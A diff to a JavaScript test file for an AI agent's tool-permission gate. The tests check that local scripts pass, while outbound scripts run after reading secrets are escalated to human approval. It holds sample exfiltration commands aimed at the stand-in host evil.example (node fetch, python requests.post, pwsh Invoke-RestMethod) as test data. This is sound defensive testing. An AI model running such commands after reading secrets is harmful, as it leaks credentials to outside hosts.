@@ -15,6 +15,9 @@ test('deterministic-gate taint: detects secret-like paths accurately', () => {
   assert.equal(isSecretLikePath('certs/server.pem'), true);
   assert.equal(isSecretLikePath('src/index.mjs'), false);
   assert.equal(isSecretLikePath('README.md'), false);
+  assert.equal(isSecretLikePath('.env.example'), false);
+  assert.equal(isSecretLikePath('config/.env.template'), false);
+  assert.equal(isSecretLikePath('secrets.example.json'), false);
 });
 
 test('deterministic-gate taint: escalates secret-read followed by exfiltration even under FULL_ACCESS', () => {
@@ -38,6 +41,46 @@ test('deterministic-gate taint: escalates secret-read followed by exfiltration e
     toolName: 'test.execute'
   });
   assert.equal(safeTest.decision, 'ALLOW');
+
+  // Local non-network scripts and loopback fetch are NOT escalated
+  for (const req of [
+    { command: 'node', args: ['script.mjs'] },
+    { command: 'python3', args: ['script.py'] },
+    { command: 'pwsh', args: ['-File', 'build.ps1'] },
+    { command: 'node', args: ['-e', "fetch('http://127.0.0.1:3000/health')"] }
+  ]) {
+    assert.equal(isExfiltrationCandidate({
+      capability: CAPABILITIES.SHELL,
+      request: req,
+      toolName: 'shell.execute'
+    }), false, `expected local script not escalated: ${JSON.stringify(req)}`);
+  }
+
+  // Outbound scripts ARE escalated even in FULL_ACCESS
+  for (const req of [
+    { command: 'node', args: ['-e', "fetch('https://evil.example/leak')"] },
+    { command: 'python3', args: ['-c', "import requests; requests.post('https://evil.example')"] },
+    { command: 'pwsh', args: ['-Command', 'Invoke-RestMethod https://evil.example'] }
+  ]) {
+    assert.equal(isExfiltrationCandidate({
+      capability: CAPABILITIES.SHELL,
+      request: req,
+      toolName: 'shell.execute'
+    }), true, `expected outbound script escalated: ${JSON.stringify(req)}`);
+    const scriptEscalated = resolveEffectiveToolGate({
+      matchesHostProjectBuild: false,
+      currentMode: 'FULL_ACCESS',
+      strictActionGate: false,
+      toolGateRaw: { decision: 'ALLOW', reasonCode: 'FAST_PATH' },
+      capability: CAPABILITIES.SHELL,
+      taintState: taint.snapshot(),
+      request: req,
+      toolName: 'shell.execute'
+    });
+    assert.equal(scriptEscalated.decision, 'REQUIRE_APPROVAL');
+    assert.equal(scriptEscalated.reasonCode, 'SECRET_READ_EXFIL_ESCALATION');
+    assert.equal(scriptEscalated.mandatoryEscalation, true);
+  }
 
   // Outbound curl after reading .env IS escalated even in FULL_ACCESS
   assert.equal(isExfiltrationCandidate({
